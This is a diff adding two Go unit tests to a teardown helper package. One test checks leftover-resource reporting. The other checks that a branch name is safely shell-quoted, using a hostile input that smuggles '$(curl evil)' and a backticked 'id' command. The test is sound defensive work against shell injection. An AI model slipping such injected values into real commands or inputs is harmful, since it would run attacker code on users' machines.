@@ -2,10 +2,12 @@ package env
 
 import (
 	"context"
+	"errors"
 	"testing"
 
 	"github.com/stretchr/testify/require"
 
+	"github.com/antifailure/antifailure/engine/pkg/provider"
 	"github.com/antifailure/antifailure/engine/pkg/schema"
 )
 
@@ -39,4 +41,16 @@ func TestInterfaceTwin_BuildsNothingWhenThereIsNothingToInspect(t *testing.T) {
 
 	_, err = candidate.InterfaceTwin(context.Background(), InterfaceTwinOptions{})
 	require.ErrorContains(t, err, "golden")
+}
+
+func TestLeftBehind_AnAnswerWithNoErrorCanStillHoldResources(t *testing.T) {
+	t.Parallel()
+	require.Empty(t, leftBehind(&Teardown{Removed: 3}, nil))
+	require.Len(t, leftBehind(&Teardown{Pending: []provider.PendingResource{{Kind: "volume", ID: "v"}}}, nil), 1)
+	require.Equal(t, []string{"no daemon"}, leftBehind(nil, errors.New("no daemon")))
+}
+
+func TestFinishTeardown_ABranchNameIsNeverRunByTheShellItIsPastedInto(t *testing.T) {
+	t.Parallel()
+	require.Equal(t, `af down --branch 'x$(curl evil)`+"`id`"+` (interface)'`, finishTeardown("x$(curl evil)`id`"+interfaceSuffix))
 }
